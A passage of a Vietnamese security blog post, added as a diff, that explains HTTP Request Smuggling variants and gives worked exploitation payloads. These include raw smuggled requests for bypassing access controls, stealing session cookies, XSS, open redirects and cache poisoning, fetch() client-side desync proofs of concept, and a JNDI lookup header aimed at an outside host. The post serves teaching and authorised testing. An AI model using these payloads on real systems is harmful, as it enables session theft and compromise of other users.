@@ -1,0 +1,953 @@
+---
+title: "HTTP Request Smuggling"
+description: "Phân tích toàn diện lỗ hổng HTTP Request Smuggling — từ nguyên lý Desync giữa Front-end và Back-end, sự khác biệt Content-Length và Transfer-Encoding, các kỹ thuật CL.TE, TE.CL, TE.TE, HTTP/2 Downgrading, Response Queue Poisoning, HTTP Request Tunnelling đến Client-Side Desync (CSD) và Pause-Based Desync."
+date: "2026-05-25"
+category: "vulnerability"
+tags: ["http-request-smuggling", "desync-attack", "http2", "web-security", "web-cache-poisoning", "portswigger"]
+thumbnail: ""
+external_link: ""
+---
+
+## 1. Tổng quan nhanh
+
+HTTP Request Smuggling là một kỹ thuật can thiệp vào cách một trang web xử lý chuỗi các HTTP Request được gửi từ một hoặc nhiều người dùng. Lỗ hổng này có bản chất cực kỳ nghiêm trọng, cho phép kẻ tấn công vượt qua các biện pháp kiểm soát bảo mật, giành quyền truy cập trái phép vào dữ liệu nhạy cảm và trực tiếp xâm phạm đến những người dùng khác của ứng dụng.
+
+Request Smuggling chủ yếu gắn liền với các Request `HTTP/1`. Tuy nhiên, các trang web hỗ trợ `HTTP/2` vẫn có thể bị tấn công tùy thuộc vào kiến trúc Back-end của chúng. Kỹ thuật này được ghi nhận lần đầu vào năm 2005 và được hồi sinh mạnh mẽ thông qua hàng loạt nghiên cứu chuyên sâu của PortSwigger (như HTTP desync attacks: Request smuggling reborn, `HTTP/2`: The sequel is always worse, và Browser-powered desync attacks: A new frontier in HTTP request smuggling).
+
+![Tổng quan HTTP Request Smuggling](/images/vulnerabilities/http-request-smuggling/image1.png)
+
+<Alert type="warning">
+**Cảnh báo Đạo đức:** Các thông tin và kỹ thuật trong bài viết này chỉ nhằm mục đích cung cấp kiến thức bảo mật, phục vụ cho việc nghiên cứu và kiểm thử trên các hệ thống đã được cấp phép. Tuyệt đối không sử dụng cho các mục đích vi phạm pháp luật.
+</Alert>
+
+## 2. Lỗ hổng hoạt động như thế nào?
+
+Các ứng dụng web ngày nay thường sử dụng một chuỗi các HTTP Server nằm giữa người dùng và logic ứng dụng cuối cùng. Người dùng gửi Request đến một Front-end server (thường là Load Balancer hoặc Reverse Proxy), và Server này sẽ chuyển tiếp Request đó đến một hoặc nhiều Back-end server. Cấu trúc này gần như bắt buộc trong các hệ thống đám mây hiện đại.
+
+Khi Front-end server chuyển tiếp các HTTP Request, nó thường gửi nhiều Request qua cùng một kết nối mạng để tối ưu hiệu suất. Giao thức hoạt động rất đơn giản: các HTTP Request được gửi nối tiếp nhau, và Server tiếp nhận phải tự xác định vị trí kết thúc của Request này và vị trí bắt đầu của Request tiếp theo.
+
+![HTTP Request Pipeline](/images/vulnerabilities/http-request-smuggling/image2.png)
+
+Điều cốt lõi là hệ thống Front-end và Back-end phải đồng thuận tuyệt đối về ranh giới giữa các Request. Nếu không, kẻ tấn công có thể gửi một Request mập mờ khiến hai Server diễn giải khác nhau. Kẻ tấn công làm cho Back-end server hiểu nhầm một phần trong Request của chúng là điểm bắt đầu của Request tiếp theo. Phần này thực chất đã được đẩy lên đầu của Request tiếp theo trên đường truyền, can thiệp trực tiếp vào cách ứng dụng xử lý Request của nạn nhân. Hiện tượng này gọi là Desync (mất đồng bộ) và mang lại hậu quả tàn khốc.
+
+![Mất đồng bộ HTTP Desync](/images/vulnerabilities/http-request-smuggling/image3.png)
+
+Hầu hết các lỗ hổng phát sinh do giao thức `HTTP/1` cung cấp hai cách khác nhau để xác định vị trí kết thúc của một Request: Header `Content-Length` và Header `Transfer-Encoding`.
+
+Header `Content-Length` chỉ định độ dài của Body tính bằng byte:
+
+```http
+POST /search HTTP/1.1
+Host: normal-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+q=smuggling
+```
+
+Header `Transfer-Encoding` chỉ định Body sử dụng Chunked encoding (dữ liệu được chia nhỏ). Body sẽ chứa một hoặc nhiều khối (chunk) dữ liệu. Mỗi Chunk bao gồm kích thước tính bằng byte theo hệ thập lục phân, theo sau là một dòng mới, và nội dung của khối đó. Thông báo kết thúc bằng một Chunk có kích thước bằng 0:
+
+```http
+POST /search HTTP/1.1
+Host: normal-website.com
+Content-Type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+
+b
+q=smuggling
+0
+```
+
+Nhiều chuyên gia bảo mật không biết rằng Chunked encoding có thể dùng trong HTTP Request vì trình duyệt hiếm khi dùng nó, và công cụ Burp Suite tự động giải nén định dạng này để thông báo dễ đọc hơn.
+
+Vì `HTTP/1` có hai phương pháp, một Message có thể sử dụng cả hai cùng lúc dẫn đến xung đột. Đặc tả HTTP quy định: Nếu cả hai Header đều xuất hiện, thì `Content-Length` phải bị bỏ qua. Tuy nhiên, khi các Server được liên kết với nhau, sự cố vẫn xảy ra do:
+- Một số Server không hỗ trợ `Transfer-Encoding`.
+- Một số Server có thể bị đánh lừa để bỏ qua `Transfer-Encoding` nếu Header bị làm rối.
+Lưu ý: Các trang web sử dụng `HTTP/2` từ đầu đến cuối vốn miễn nhiễm với Request Smuggling do `HTTP/2` có cơ chế tính độ dài rõ ràng. Tuy nhiên, rất nhiều trang web nhận `HTTP/2` ở Front-end nhưng lại dịch nó sang `HTTP/1` để gửi cho Back-end. Quá trình này gọi là HTTP Downgrading và nó mở ra hàng loạt bề mặt tấn công mới.
+
+## 3. Các biến thể và Phân loại
+
+Bề mặt tấn công của HTTP Request Smuggling vô cùng rộng lớn, được phân chia thành các biến thể từ cơ bản đến phức tạp như sau:
+- **CL.TE**: Front-end sử dụng `Content-Length`, Back-end sử dụng `Transfer-Encoding`.
+- **TE.CL**: Front-end sử dụng `Transfer-Encoding`, Back-end sử dụng `Content-Length`.
+- **TE.TE**: Cả hai Server đều hỗ trợ `Transfer-Encoding`, nhưng kẻ tấn công làm rối Header này để ép một trong hai Server bỏ qua nó.
+- **HTTP/2 Downgrading (H2.CL / H2.TE)**: Front-end dùng cơ chế độ dài của `HTTP/2`, nhưng lại truyền Header `Content-Length` hoặc `Transfer-Encoding` độc hại xuống Back-end `HTTP/1`.
+
+![Kiến trúc HTTP/2 Downgrading](/images/vulnerabilities/http-request-smuggling/image4.png)
+
+- **CRLF Injection & HTTP/2 Request Splitting**: Lợi dụng đặc tính nhị phân của `HTTP/2` để chèn ký tự ngắt dòng vào giữa Header, khiến Back-end `HTTP/1` chẻ nó thành nhiều Header hoặc tách thành một Request hoàn toàn mới.
+- **Response Queue Poisoning**: Smuggle một Request hoàn chỉnh để nhận về hai Response, làm hỏng toàn bộ hàng đợi Response của những người dùng khác.
+- **HTTP Request Tunnelling**: Giấu Request thứ hai hoàn toàn khỏi Front-end, áp dụng khi hệ thống không cho phép tái sử dụng kết nối giữa các người dùng khác nhau.
+
+![HTTP Request Tunnelling](/images/vulnerabilities/http-request-smuggling/image5.jpeg)
+
+- **CL.0 / 0.CL / H2.0**: Server hoàn toàn phớt lờ Header `Content-Length` và coi độ dài Body luôn bằng 0.
+- **Client-Side Desync (CSD)**: Sử dụng trình duyệt của nạn nhân để tự làm Desync kết nối của chính họ với máy chủ.
+- **Pause-Based Desync**: Cố tình tạm dừng giữa lúc gửi Request để ép máy chủ Timeout nhưng vẫn giữ nguyên kết nối.
+## 4. Hướng dẫn khai thác thực tế
+
+### 4.1. Khai thác CL.TE, TE.CL và TE.TE
+
+Đây là các dạng tấn công cổ điển thao túng định dạng `HTTP/1`. Bạn cần chỉnh Protocol trong công cụ Burp Repeater về `HTTP/1`.1 thông qua mục Request attributes ở bảng Inspector.
+
+CL.TE: Front-end đếm Body bằng `Content-Length`, Back-end xử lý Chunked encoding.
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+SMUGGLED
+```
+
+Front-end đẩy toàn bộ 13 byte. Back-end gặp Chunk kích thước 0 nên kết thúc Request, bỏ lại chuỗi SMUGGLED làm điểm bắt đầu cho Request tiếp theo.
+
+TE.CL: Front-end xử lý Chunked, Back-end dùng `Content-Length`.
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 3
+Transfer-Encoding: chunked
+
+8
+SMUGGLED
+0
+```
+
+Cần tắt tính năng Update `Content-Length` trong Burp Repeater và đảm bảo có chuỗi \r\n\r\n sau số 0. Back-end chỉ đọc 3 byte đầu, bỏ lại SMUGGLED trên kết nối.
+
+TE.TE: Làm rối Header để một trong hai Server bỏ qua nó:
+
+```http
+# 1. Thêm ký tự bất kỳ vào giá trị
+Transfer-Encoding: xchunked
+
+# 2. Thêm khoảng trắng trước dấu hai chấm
+Transfer-Encoding : chunked
+
+# 3. Gửi 2 Header, một Header có giá trị không hợp lệ
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+
+# 4. Sử dụng ký tự Tab ([tab]) trước chunked
+Transfer-Encoding:	chunked
+
+# 5. Thêm khoảng trắng ([space]) trước tên Header
+ Transfer-Encoding: chunked
+
+# 6. Sử dụng Line Folding (ngắt dòng bằng [\n]) để tiêm Header
+X: X[\n]Transfer-Encoding: chunked
+
+# 7. Tách tên Header và dấu hai chấm bằng ký tự xuống dòng
+Transfer-Encoding
+: chunked
+```
+
+### 4.2. Vượt qua các biện pháp bảo mật của Front-end
+
+Nếu Front-end server kiểm soát quyền truy cập và Back-end tin tưởng tuyệt đối vào Front-end, bạn có thể lách qua:
+
+```http
+POST /home HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 62
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Foo: xGET /home HTTP/1.1
+Host: vulnerable-website.com
+```
+
+Front-end thấy hai Request /home. Back-end nhận một Request /home và một /admin nên nó tự động cấp quyền truy cập.
+
+### 4.3. Tiết lộ cách Front-end ghi đè Request
+
+Front-end thường ghi đè Request trước khi gửi cho Back-end (ví dụ thêm X-Forwarded-For). Để xem Front-end đã thêm gì: Tìm tham số bị phản chiếu trên màn hình, xáo trộn để nó nằm cuối Body, rồi Smuggle:
+
+Request gốc có chứa dữ liệu phản chiếu:
+
+```http
+POST /login HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 28
+
+email=wiener@normal-user.net
+```
+
+Phản hồi nhận được:
+
+```html
+<input id="email" value="wiener@normal-user.net" type="text">
+```
+
+Thực hiện Smuggling:
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 130
+Transfer-Encoding: chunked
+
+0
+
+POST /login HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 100
+
+email=POST /login HTTP/1.1
+Host: vulnerable-website.com
+...
+```
+
+Back-end sẽ coi Request bình thường của người dùng tiếp theo là giá trị của tham số email và in toàn bộ nội dung (kể cả các Header bị ghi đè) lên màn hình:
+
+```html
+<input id="email" value="POST /login HTTP/1.1
+Host: vulnerable-website.com
+X-Forwarded-For: 1.3.3.7
+X-Forwarded-Proto: https
+X-TLS-Bits: 128
+X-TLS-Cipher: ECDHE-RSA-AES128-GCM-SHA256
+X-TLS-Version: TLSv1.2
+x-nr-external-service: external
+...
+```
+
+Vì bạn không biết Front-end sẽ thêm bao nhiêu byte, nên thuộc tính `Content-Length` của Request độc hại sẽ quyết định việc Back-end đọc bao nhiêu byte. Giải pháp là phỏng đoán một giá trị lớn hơn một chút so với Request đã gửi, sau đó tăng dần (thử nghiệm nhiều lần) cho đến khi bạn lấy được mọi thông tin quan tâm mà không bị đứt kết nối (Timeout).
+
+### 4.4. Vượt qua xác thực Client
+
+Hệ thống xác thực Mutual TLS thường truyền thông tin xác thực qua một Header ẩn. Bạn có thể tự tiêm Header này vào Request vì nó tàng hình trước Front-end, qua đó tránh bị hệ thống ghi đè:
+
+```http
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: x-www-form-urlencoded
+Content-Length: 64
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+X-SSL-CLIENT-CN: administrator
+Foo: x
+```
+
+### 4.5. Đánh cắp Request của người dùng khác
+
+Để đánh cắp Request (bao gồm Session Token), hãy Smuggle một Request vào chức năng lưu trữ dữ liệu như gửi bình luận, email, hồ sơ.
+
+```http
+GET / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 330
+
+0
+
+POST /post/comment HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 400
+Cookie: session=BOe1lFDosZ9lk7NLUpWcG8mjiwbeNZAO
+
+csrf=SmsWiwIJ07Wg5oqX87FfUVkMThn9VzO0&postId=2&name=Carlos+Montoya&email=carlos%40normal-user.net&website=https%3A%2F%2Fnormal-user.net&comment=
+```
+
+`Content-Length` đặt 400 nhưng Body chỉ gửi 144 byte. Khi nạn nhân gửi Request, nó sẽ bị dán vào tham số comment và lưu lên Blog:
+
+```http
+POST /post/comment HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 400
+Cookie: session=BOe1lFDosZ9lk7NLUpWcG8mjiwbeNZAO
+
+csrf=SmsWiwIJ07Wg5oqX87FfUVkMThn9VzO0&postId=2&name=Carlos+Montoya&email=carlos%40normal-user.net&website=https%3A%2F%2Fnormal-user.net&comment=GET / HTTP/1.1
+Host: vulnerable-website.com
+Cookie: session=jJNLJs2RKpbg9EQ7iWrcfzwaTvMw81Rj
+...
+```
+
+Nếu bạn gặp lỗi Timeout, nguyên nhân có khả năng là do giá trị `Content-Length` bạn chỉ định lớn hơn độ dài thực tế của Request từ nạn nhân. Hãy giảm dần giá trị này xuống cho đến khi thành công. Quá trình đánh cắp sẽ tự dừng lại khi gặp ký tự phân cách (như dấu & trong định dạng URL-encoded).
+
+### 4.6. Khai thác Reflected XSS & Open Redirect
+
+Kết hợp Smuggling với Reflected XSS mang lại ưu thế lớn: Không cần sự tương tác từ nạn nhân và có thể khai thác Payload XSS ở các HTTP Header (như User-Agent).
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 63
+Transfer-Encoding: chunked
+
+0
+
+GET / HTTP/1.1
+User-Agent: <script>alert(1)</script>
+Foo: X
+```
+
+Để tạo Open Redirect, lợi dụng hành vi tự động chuyển hướng thư mục của máy chủ Apache/IIS:
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 54
+Transfer-Encoding: chunked
+
+0
+
+GET /home HTTP/1.1
+Host: attacker-website.com
+Foo: X
+```
+
+Request của người dùng tiếp theo sẽ bị dẫn dụ bởi `Host` header của Hacker:
+
+```http
+GET /home HTTP/1.1
+Host: attacker-website.com
+Foo: XGET /scripts/include.js HTTP/1.1
+Host: vulnerable-website.com
+```
+
+```http
+HTTP/1.1 301 Moved Permanently
+Location: https://attacker-website.com/home/
+```
+
+Bạn cũng có thể áp dụng chuyển hướng URL tương đối thông qua giao thức:
+
+```http
+GET /example HTTP/1.1
+Host: normal-website.com
+```
+
+```http
+HTTP/1.1 301 Moved Permanently
+Location: /example/
+```
+
+```http
+GET //attacker-website.com/example HTTP/1.1
+Host: vulnerable-website.com
+```
+
+```http
+HTTP/1.1 301 Moved Permanently
+Location: //attacker-website.com/example/
+```
+
+### 4.7. Web Cache Poisoning & Web Cache Deception
+
+Sự khác biệt giữa hai kỹ thuật:
+
+Trong Web Cache Poisoning, kẻ tấn công khiến hệ thống lưu trữ nội dung độc hại vào Cache, và nội dung này được Cache phân phối cho những người dùng khác.
+
+Trong Web Cache Deception, kẻ tấn công khiến hệ thống lưu trữ nội dung nhạy cảm của một người dùng khác vào Cache, sau đó kẻ tấn công sẽ tự mình truy cập vào Cache để đọc nội dung đó.
+
+Web Cache Poisoning: Smuggle một Open Redirect và để Front-end lưu nó vào Cache. Khi nạn nhân yêu cầu file tĩnh, họ sẽ nhận được chuyển hướng độc hại.
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 59
+Transfer-Encoding: chunked
+
+0
+
+GET /home HTTP/1.1
+Host: attacker-website.com
+Foo: XGET /static/include.js HTTP/1.1
+Host: vulnerable-website.com
+```
+
+Phản hồi được lưu vào Cache vĩnh viễn cho URL /static/include.js:
+
+```http
+GET /static/include.js HTTP/1.1
+Host: vulnerable-website.com
+```
+
+```http
+HTTP/1.1 301 Moved Permanently
+Location: https://attacker-website.com/home/
+```
+
+Web Cache Deception: Smuggle một Request trỏ đến dữ liệu nhạy cảm của nạn nhân, khiến Front-end lưu dữ liệu này dưới dạng một file tĩnh giả mạo (/static/some-image.png). Kẻ tấn công sau đó tự truy cập link ảnh này để lấy dữ liệu.
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 43
+Transfer-Encoding: chunked
+
+0
+
+GET /private/messages HTTP/1.1
+Foo: X
+```
+
+Request của nạn nhân bị nối vào:
+
+```http
+GET /private/messages HTTP/1.1
+Foo: XGET /static/some-image.png HTTP/1.1
+Host: vulnerable-website.com
+Cookie: sessionId=q1jn30m6mqa7nbwsa0bhmbr7ln2vmh7z
+...
+```
+
+Phản hồi lưu vào Cache cho đường dẫn tĩnh:
+
+```http
+GET /static/some-image.png HTTP/1.1
+Host: vulnerable-website.com
+```
+
+```http
+HTTP/1.1 200 Ok
+...
+<h1>Your private messages</h1>
+...
+```
+
+Hạn chế là kẻ tấn công phải tải một lượng lớn URL tĩnh để mò ra nội dung do không biết Request của nạn nhân trúng vào thời điểm nào.
+
+### 4.8. Khai thác HTTP/2 Downgrading
+
+Cần bật tùy chọn Allow `HTTP/2` ALPN override trong cài đặt Burp Repeater để phát hiện các trang web hỗ trợ `HTTP/2` ngầm. `HTTP/2` định tuyến ranh giới bằng Frames (độ dài xác định trước).
+
+Lỗ hổng H2.CL: Front-end truyền thẳng Header content-length độc hại do Hacker tiêm vào xuống Back-end. Front-end (`HTTP/2`):
+
+```http
+:method POST
+:path /example
+:authority vulnerable-website.com
+content-type application/x-www-form-urlencoded
+content-length 0
+```
+
+```http
+GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 10
+
+x=1
+```
+
+Back-end (`HTTP/1`):
+
+```http
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 0
+
+GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 10
+
+x=1GET / HT
+```
+
+Lỗ hổng H2.TE: Front-end không chịu gỡ bỏ Header transfer-encoding không tương thích của `HTTP/2`. Front-end (`HTTP/2`):
+
+```http
+:method POST
+:path /example
+:authority vulnerable-website.com
+content-type application/x-www-form-urlencoded
+transfer-encoding chunked
+
+0
+
+GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Foo: bar
+```
+
+Back-end (`HTTP/1`):
+
+```http
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Foo: bar
+```
+
+CRLF Injection & `HTTP/2` Request Splitting: Nhồi \r\n vào giá trị Header sẽ an toàn trên `HTTP/2` vì ranh giới được quản lý bằng Frames, nhưng khi hạ cấp xuống `HTTP/1`, nó sẽ chẻ Header làm hai hoặc cắt hẳn thành Request mới. Cách này cực kỳ hữu ích khi Back-end xác minh chặt chẽ `Content-Length` và không hỗ trợ Chunked encoding.
+
+```http
+:method GET
+:path /
+:authority vulnerable-website.com
+foobar\r\n\r\nGET /admin HTTP/1.1\r\nHost: vulnerable-website.com
+```
+
+Cần chú ý dịch chuyển vị trí của `Host` Header do bạn tiêm vào để nó lọt đúng vào Request đầu tiên, đề phòng Front-end tự chèn thêm `Host` Header vào cuối danh sách.
+
+```http
+:method GET
+:path /
+:authority vulnerable-website.com
+foobar\r\n
+Host: vulnerable-website.com\r\n\r\n
+GET /admin HTTP/1.1
+```
+
+### 4.9. Khai thác Response Queue Poisoning
+
+Bằng cách Smuggle một Request hoàn chỉnh, Back-end nhận 2 Request trọn vẹn và trả 2 Response. Tuy nhiên Front-end chỉ biết 1 nên giữ Response thứ hai trong hàng đợi. Nạn nhân gửi Request tiếp theo sẽ nhận ngay Response độc hại này. Bắt buộc phải là Request hoàn chỉnh, vì nếu Smuggle Request dang dở, các byte thừa sẽ khiến Back-end báo lỗi và đóng kết nối.
+
+![Response Queue Poisoning](/images/vulnerabilities/http-request-smuggling/image6.png)
+
+Nguyên lý ngắt kết nối do các byte thừa: Front-end (CL):
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: x-www-form-urlencoded
+Content-Length: 120
+Transfer-Encoding: chunked
+
+0
+
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: x-www-form-urlencoded
+Content-Length: 25
+
+x=GET / HTTP/1.1
+Host: vulnerable-website.com
+```
+
+Back-end (TE):
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: x-www-form-urlencoded
+Content-Length: 120
+Transfer-Encoding: chunked
+
+0
+
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: x-www-form-urlencoded
+Content-Length: 25
+
+x=GET / HTTP/1.1
+Host: vulnerable-website.com
+```
+
+Để đầu độc hàng đợi thành công, dùng Request hoàn chỉnh: Front-end (CL):
+
+```http
+POST / HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n
+Content-Type: x-www-form-urlencoded\r\n
+Content-Length: 61\r\n
+Transfer-Encoding: chunked\r\n\r\n
+0\r\n\r\n
+GET /anything HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n\r\nGET / HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n\r\n
+```
+
+Back-end (TE):
+
+```http
+POST / HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n
+Content-Type: x-www-form-urlencoded\r\n
+Content-Length: 61\r\n
+Transfer-Encoding: chunked\r\n\r\n
+0\r\n\r\nGET /anything HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n\r\nGET / HTTP/1.1\r\n
+Host: vulnerable-website.com\r\n\r\n
+```
+
+Việc đóng kết nối TCP phụ thuộc vào từng Server, nhưng mức mặc định phổ biến là Server sẽ ngắt kết nối sau khi xử lý đúng 100 requests. Việc lặp lại đòn tấn công trên kết nối mới là rất dễ dàng.
+
+### 4.10. Khai thác HTTP Request Tunnelling
+
+Khi hệ thống không cho phép tái sử dụng kết nối.
+
+Rò rỉ Internal Headers: Ép Front-end dán Header nội bộ vào Body của Request.
+
+```http
+:method POST
+:path /comment
+:authority vulnerable-website.com
+content-type application/x-www-form-urlencoded
+foo bar\r\nContent-Length: 200\r\n\r\ncomment=
+x 1
+```
+
+Back-end xử lý:
+
+```http
+POST /comment HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 200
+
+comment=X-Internal-Header: secret
+Content-Length: 3
+
+x=1
+```
+
+Non-blind Tunnelling: Dùng lệnh HEAD để nhận Response có `Content-Length` nhưng không có Body. Việc này thường lấy độ dài của tài nguyên nếu yêu cầu đó là GET. Nếu Front-end cố đọc theo `Content-Length` này, nó sẽ đọc lố sang Response của Request bị giấu.
+
+```http
+:method HEAD
+:path /example
+:authority vulnerable-website.com
+foo bar\r\n\r\nGET /tunnelled HTTP/1.1\r\nHost: vulnerable-website.com\r\nX: x
+```
+
+Response trả về bị đọc lố và cắt ngang:
+
+```http
+:status 200
+content-type text/html
+content-length 131
+```
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html
+Content-Length: 4286
+
+<!DOCTYPE html>
+<h1>Tunnelled</h1>
+<p>This is a tunnelled respo
+```
+
+Việc cân bằng số byte này đòi hỏi kỹ thuật thử nghiệm và điều chỉnh. Các giải pháp bao gồm:
+
+Đổi Endpoint khác có tài nguyên trả về độ dài phù hợp hơn.
+
+Dùng một input bị phản chiếu ở Request ban đầu để tiêm các ký tự đệm (padding) nếu tài nguyên quá ngắn.
+
+Dùng một input bị phản chiếu ở Request bị giấu để tiêm ký tự đệm nếu Response quá ngắn.
+
+Web Cache Poisoning qua `HTTP/2` Tunnelling: Kết hợp Tunnelling để trộn Header từ một Response với Body của Response khác. Nếu Body là JSON chứa Payload XSS chưa được encode, bạn có thể ép nó chui vào bên trong một Response có Content-Type: text/html. Bản thân file JSON là vô hại, nhưng khi bị đánh lừa là HTML, mã độc sẽ kích hoạt.
+
+```http
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{ "name" : "test<script>alert(1)</script>" }
+[etc.]
+```
+
+Response lưu vào Cache bị nhiễm độc:
+
+```http
+:status 200
+content-type text/html
+content-length 174
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{ "name" : "test<script>alert(1)</script>" }
+[etc.]
+```
+
+0.CL Request Smuggling: Front-end bỏ qua `Content-Length`, Back-end thì xử lý. Dù thường gây treo kết nối, kẻ tấn công có thể dùng một gadget phản hồi sớm (khiến Back-end phản hồi ngay cả trước khi nhận được toàn bộ Body) kết hợp với Desync kép để bẻ khóa hoàn toàn giới hạn này.
+
+### 4.11. Khai thác CL.0 Request Smuggling
+
+Back-end coi độ dài luôn bằng 0 và kết thúc tại dòng Header. Thường xảy ra ở Static files, Server-level redirects, hoặc các Endpoint không dự tính có lệnh POST nên mặc định không có body.
+
+```http
+POST /vulnerable-endpoint HTTP/1.1
+Host: vulnerable-website.com
+Connection: keep-alive
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 34
+
+GET /hopefully404 HTTP/1.1
+Foo: xGET / HTTP/1.1
+Host: vulnerable-website.com
+```
+
+Response chứng minh Back-end coi GET làm 1 request riêng biệt:
+
+```http
+HTTP/1.1 200 OKHTTP/1.1 404 Not Found
+```
+
+Để kích hoạt lỗi này, hãy tạo lỗi cấp máy chủ bằng các Header dị dạng hoặc sử dụng thư mục ẩn để Back-end nhả kết nối ra thay vì đọc Body:
+
+```http
+Referer: https://evil-user.net/?%00
+Content-Type: application/x-www-form-urlencoded; charset=null, boundary=x
+
+GET /%2e%2e%2f HTTP/1.1
+```
+
+Hoặc gửi GET request có chứa Header `Content-Length` bị làm rối để che giấu nó khỏi Back-end nhưng vẫn lừa được Front-end. Biến thể H2.0 xảy ra khi Back-end từ chối xử lý `Content-Length` của một Request được hạ cấp từ `HTTP/2`.
+
+### 4.12. Khai thác Client-Side Desync (CSD)
+
+Khai thác CL.0 thông qua trình duyệt của nạn nhân. Yêu cầu trình duyệt: Việc sử dụng bất kỳ HTTP Proxy nào cũng có thể tác động đáng kể đến sự thành công, do đó phải tắt hoàn toàn Proxy và Extensions, dùng trực tiếp Chrome DevTools (tab Network), bật Preserve log và hiển thị Connection ID. Phải truy cập trang web mồi nhử từ một tên miền khác bằng giao thức HTTPS.
+
+4 giai đoạn của CSD Attack:
+
+Nạn nhân truy cập vào trang web do Hacker kiểm soát có chứa mã JavaScript độc hại.
+
+JavaScript ép trình duyệt nạn nhân gửi Request đến hệ thống mục tiêu, mang theo một Payload độc hại nằm trong Body.
+
+Phần Payload độc hại bị bỏ lại trên socket TCP/TLS sau khi Server phản hồi xong Request ban đầu, gây Desync kết nối của trình duyệt.
+
+JavaScript tiếp tục kích hoạt Follow-up request đi qua chính kết nối vừa bị nhiễm độc, và bị nối vào Payload trước đó.
+
+PoC JavaScript bằng fetch():
+
+```javascript
+fetch('https://vulnerable-website.com/vulnerable-endpoint', {
+  method: 'POST',
+  body: 'GET /hopefully404 HTTP/1.1\r\nFoo: x',
+  mode: 'no-cors',
+  credentials: 'include'
+}).then(() => {
+  location = 'https://vulnerable-website.com/'
+})
+```
+
+Tùy chọn credentials: 'include' cực kỳ quan trọng vì nó ép trình duyệt tiêm độc vào Pool kết nối dành riêng cho các Request có chứa Cookie.
+
+Xử lý Redirect trong CSD: Để trình duyệt không bám theo Redirect, dùng mode: 'cors' ép lỗi CORS rồi bắt lỗi bằng .catch().
+
+```javascript
+fetch('https://vulnerable-website.com/redirect-me', {
+  method: 'POST',
+  body: 'GET /hopefully404 HTTP/1.1\r\nFoo: x',
+  mode: 'cors',
+  credentials: 'include'
+}).catch(() => {
+  location = 'https://vulnerable-website.com/'
+})
+```
+
+CSD Cache Poisoning: Đánh lừa Cache trình duyệt bằng Open Redirect. Phải dùng điều hướng cấp cao nhất (location=...) thay vì fetch() để đánh vào đúng phân vùng Cache. Nếu nạn nhân rơi vào vòng lặp chuyển hướng vô hạn thì đòn tấn công chưa thực sự hiệu quả, cần sử dụng các câu lệnh điều kiện trong script để kiểm tra trạng thái hiển thị.
+
+```html
+<script>
+fetch('https://vulnerable-website.com/desync-vector', {
+  method: 'POST',
+  body: 'GET /redirect-me HTTP/1.1\r\nFoo: x',
+  credentials: 'include',
+  mode: 'no-cors'
+}).then(() => {
+  location = 'https://vulnerable-website.com/resources/target.js'
+})
+</script>
+```
+
+Tạo Polyglot Payload giấu HTML trong Comment JS:
+
+```javascript
+alert(1);
+/*
+<script>
+fetch( ... )
+</script>
+*/
+```
+
+Chuyển hướng tấn công (Pivoting): Ép trình duyệt nạn nhân gửi CSD để tấn công mạng nội bộ hoặc hệ thống ẩn bằng cách thao túng Header nội bộ. Một số trình duyệt đang cố gắng phát triển các bản vá cho kiểu tấn công này, nhưng chúng thường chỉ đạt được độ bao phủ một phần. Các nghiên cứu cũng chỉ ra khả năng lách qua các bộ lọc `Host` Header bằng cách sử dụng các lỗ hổng trạng thái kết nối.
+
+```http
+POST /vulnerable-endpoint HTTP/1.1
+Host: vulnerable-website.com
+User-Agent: Mozilla/5.0 etc.
+Content-Length: 86
+
+GET / HTTP/1.1
+Host: vulnerable-website.com
+User-Agent: ${jndi:ldap://x.oastify.com}
+```
+
+### 4.13. Khai thác Pause-Based Desync
+
